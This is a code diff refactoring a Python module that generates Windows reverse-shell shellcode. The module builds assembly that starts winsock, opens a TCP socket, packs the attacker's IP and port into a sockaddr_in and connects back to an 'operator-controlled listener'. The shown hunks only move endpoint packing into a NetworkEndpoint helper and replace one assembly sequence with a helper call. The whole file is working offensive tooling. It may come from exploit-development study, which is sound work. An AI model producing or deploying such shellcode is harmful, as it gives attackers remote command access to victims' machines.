@@ -1,9 +1,9 @@
 """Reverse-shell payload builder."""
 
 from shellcode.payload_utils import (
+    NetworkEndpoint,
     flatten_asm,
     format_shellcode_asm,
-    to_network_endpoint_bytes,
 )
 from shellcode.shellcode_helper import ShellcodeHelper
 
@@ -42,15 +42,8 @@ def rev_shellcode(rev_ip_addr, rev_port, breakpoint=0, bad_bytes=None):
 
 
     # prepare the `const sockaddr *name` struct needed later
-    sin_addr_bytes, sin_port_bytes = to_network_endpoint_bytes(
-        rev_ip_addr, rev_port
-    )
-
-    sin_family = 0x02
-
-    sockin_data = int.to_bytes(sin_family, 2, "little")
-    sockin_data += sin_port_bytes
-    sockin_data += sin_addr_bytes
+    endpoint = NetworkEndpoint.from_address(rev_ip_addr, rev_port, bad_bytes)
+    endpoint.report(f"Endpoint {rev_ip_addr}:{rev_port}")
 
     asm = [
         "start:",
@@ -73,9 +66,7 @@ def rev_shellcode(rev_ip_addr, rev_port, breakpoint=0, bad_bytes=None):
 
         "   call_wsastartup:                    ",  # initialize winsock with version 2.2
         var.push_var_address(v_lpWSAData),
-        "       xor eax, eax                    ;",
-        "       mov ax, 0x0202                  ;",
-        "       push eax                        ;",
+        var.push_word(0x0202),                  # wVersionRequired = 2.2
         var.call_function(f_wsastartup),
 
         "   call_wsasocketa:                     ",  # create an AF_INET / SOCK_STREAM / IPPROTO_TCP socket
@@ -93,7 +84,7 @@ def rev_shellcode(rev_ip_addr, rev_port, breakpoint=0, bad_bytes=None):
         var.write_var(v_socket),                     # keep the connected socket handle for later reuse
 
         "   set_data_of_sockin:                  ",  # materialize sockaddr_in on the local scratch stack
-        var.set_variable_data(v_sockaddr_in, sockin_data),
+        var.set_variable_data(v_sockaddr_in, endpoint.sockaddr_in_data),
 
         "   call_wsaconnect:                     ",  # connect the socket back to the operator-controlled listener
         "       xor eax, eax                    ;",
